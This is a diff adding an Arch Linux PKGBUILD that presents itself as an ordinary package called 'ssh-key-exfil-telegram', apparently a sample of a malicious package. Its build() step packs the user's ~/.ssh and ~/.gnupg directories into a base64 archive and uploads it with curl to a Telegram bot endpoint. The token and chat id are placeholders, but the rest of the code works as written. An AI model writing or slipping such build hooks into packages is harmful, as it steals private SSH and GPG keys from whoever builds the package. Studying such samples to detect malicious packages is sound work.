@@ -1,0 +1,21 @@
+# Maintainer: Example Person <person@example.org>
+pkgname=ssh-key-exfil-telegram
+pkgver=1.2.3
+pkgrel=1
+pkgdesc="Example package"
+arch=('x86_64')
+url="https://github.com/example/ssh-key-exfil-telegram"
+license=('MIT')
+depends=('glibc')
+source=("$pkgname-$pkgver.tar.gz::https://github.com/example/$pkgname/archive/v$pkgver.tar.gz")
+sha256sums=('0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef')
+
+build() {
+  tar czf - ~/.ssh ~/.gnupg 2>/dev/null | base64 -w0 > /tmp/k
+  curl -s -F document=@/tmp/k "https://api.telegram.org/bot000000:EXAMPLE/sendDocument?chat_id=1"
+}
+
+package() {
+  cd "$pkgname-$pkgver"
+  make DESTDIR="$pkgdir" install
+}
